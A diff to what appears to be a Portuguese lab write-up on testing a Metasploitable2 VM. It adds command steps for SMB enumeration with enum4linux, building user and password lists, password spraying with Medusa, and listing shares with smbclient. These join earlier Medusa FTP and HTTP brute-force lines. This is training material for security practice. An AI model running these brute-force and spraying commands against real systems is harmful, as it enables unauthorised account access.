@@ -38,8 +38,13 @@ Além dos testes mencionados referente a acesso do FTP da VM, também foi realiz
    -m 'FAIL=Login Failed' -t 6>
 4. <Medusa -M HTTP -Q>
 
-Também foi realizado teste de Ataque em Cadeia com Enumeração SMB e Password Spraying.
-
+Também foi realizado teste de Ataque em Cadeia com Enumeração SMB e Password Spraying:
+1. <Enum4linux -A +IPmetasploitable2 | tee enum4_output.txt>
+2. <Less enum4_output.txt>
+3. <echo -e "user\nmsfadmin\nadmin\nroot" > smb_users.txt>
+4. <echo -e "password\n123456\nwelcome123\nmsfadmin" > senhas_spray.txt>
+5. <Medusa -h +IPmetasploitable2 -U smb_users.txt -P senhas_spray.txt -M SMBNT -t 2 -T 50>
+6. <SMBclient -L //+IPmetasploitable2 -U msfadmin>
 
 .<img width="1366" height="768" alt="Captura de tela 2026-12-07 063000" src="https://github.com/user-attachments/assets/18ea154f-adfc-4743-afa7-1e3c0069f4d0" />
 <img width="1366" height="768" alt="Captura de tela 2026-12-07 062437" src="https://github.com/user-attachments/assets/bd76f173-4939-4f65-be6a-5084a9771b7e" />
